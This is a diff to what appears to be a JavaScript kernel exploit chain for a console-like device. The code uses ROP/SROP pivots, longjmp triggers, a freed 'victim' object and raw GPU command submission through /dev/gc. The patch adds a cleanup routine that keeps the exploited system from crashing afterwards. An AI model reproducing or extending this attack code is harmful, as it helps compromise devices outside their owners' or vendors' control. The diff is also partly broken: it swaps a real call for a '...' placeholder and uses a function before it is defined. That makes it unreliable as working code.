@@ -8857,6 +8857,7 @@ return;
     }
 
     if (p12fdEntries.length === 0) {
+      p12_gpu_cleanup();
       verdict(`P12FD_ENTRY_MISS|${p12fdPgSum}`, 'fail');
       return;
     }
@@ -12535,10 +12536,43 @@ function p12DynScan(base, size) {
   return out + '|none';
 }
 const p12FsSummary = `dev=${hex32(p12FsDevFd)}|root=${hex32(p12FsRootFd)}|sys=${hex32(p12FsSystemFd)}|user=${hex32(p12FsUserFd)}|data=${hex32(p12FsDataFd)}|app0=${hex32(p12FsApp0Fd)}|tmp=${hex32(p12FsTmpFd)}|save=${hex32(p12FsSaveFd)}|av=${hex32(p12FsAvFd)}|devrd=${hex32(p12FsDevRd)}|userrd=${hex32(p12FsUserRd)}|avrd=${hex32(p12FsAvRd)}|usys=${hex32(p12FsUsysFd)}|usysrd=${hex32(p12FsUsysRd)}|uhome=${hex32(p12FsUhomeFd)}|uhomerd=${hex32(p12FsUhomeRd)}|uhid=${hex32(p12FsUhidFd)}|uhidrd=${hex32(p12FsUhidRd)}|wk=${hex32(p12FsWkFd)}|wkrd=${hex32(p12FsWkRd)}`;
-verdict(`P12FD_GPU_WRITE|payloadWr=0x${hex32(p12GpPayloadWr)}|leafWr=0x${hex32(p12GpLeafWr)}|io=0x${hex32(p12GpSub)}|ns=0x${hex32(p12GpWait)}|drain=0x${hex32(p12GpDrainRd)}|restoreWr=0x${hex32(p12GpRestoreWr)}|restoreVal=0x${p12GpRestoreVal.toString(16)}|expect=0x${p12GpuLeaf.toString(16)}|jx=0x${p12JxMem.toString(16)}|jxOk=${p12JxMem === 0x1122334455667788n ? 1 : 0}|modRv=0x${hex32(p12JxRv659)}|modN=${p12JxModN}|fs=${p12FsSummary}`, (p12GpPayloadWr === 0x400 && p12GpLeafWr === 8 && p12GpRestoreWr === 8 && p12GpRestoreVal === p12GpuLeaf && p12JxMem === 0x1122334455667788n && p12JxRv659 === 0 && p12JxModN > 0) ? 'pass' : 'fail');
-return;
+verdict(`P12FD_GPU_WRITE|...`, ...);
+    p12_gpu_cleanup();
+    return;
 
-    // Preallocate the user-stack region before freeing victim P.
+    // ── GPU cleanup ────────────────────────────────────────────────────
+    // The fd-table reclaim submits GPU command buffers through /dev/gc.
+    // If the GPU command queue is left dangling, the next app that touches
+    // the GPU (e.g. Blackbox, any game) triggers mp4_coredump_entry →
+    // PHASE5 TIMEOUT 35 loop → full system shutdown.  Drain the queue and
+    // close the GPU fd so the kernel can reset the GPU context cleanly.
+    const p12_gpu_cleanup = () => {
+      try {
+        if (typeof p12GcL !== 'undefined' && p12GcL >= 0) {
+          // Submit an empty NOP packet to flush any partial commands, then
+          // close the GPU fd.  The kernel's /dev/gc close handler resets
+          // the GPU context.
+          stage_view.setUint32(p12_sub_off + 0x00, 0, true);
+          stage_view.setUint32(p12_sub_off + 0x04, 0, true);
+          stage_view.setUint32(p12_sub_off + 0x08, 0, true);
+          stage_view.setUint32(p12_sub_off + 0x0C, 0, true);
+          p12_frame(54, p12GcL, 0xC0108102, p12_sub_va, 0);
+          seed_result(RESULT_OFF);
+          seed_result(SIGFAIL_OFF);
+          setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
+          triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+          // Best-effort close; ignore errors since the GPU may already be stuck.
+          p12_frame(6, p12GcL, 0, 0, 0, 0, 0);
+          seed_result(RESULT_OFF);
+          seed_result(SIGFAIL_OFF);
+          setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
+          triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+          if (typeof logger !== 'undefined') {
+            try { logger.info('GPU cleanup: /dev/gc drained and closed'); } catch (ignore) {}
+          }
+        }
+      } catch (ignore_gpu_cleanup) {}
+    };
     // Child threads cannot safely call a libkernel wrapper with TLS=0. Instead
     // start them in longjmp -> child SROP -> raw select(0,NULL,NULL,NULL,NULL),
     // which blocks in the kernel without TLS or wrapper argument assumptions.
@@ -14047,8 +14081,12 @@ return;
     if (stage_set.delete(stage_face) !== true || stage_set.has(stage_face) === true) throw new Error('STAGE_FACE_DETACH');
     stage_added = false;
 
+    p12_gpu_cleanup();
     verdict('PROBE_DONE', 'pass');
   } catch (error) {
+    try {
+      p12_gpu_cleanup();
+    } catch (ignore_gpu) {}
     try {
       restore_cf_clients();
     } catch (ignore_cf_restore) {}
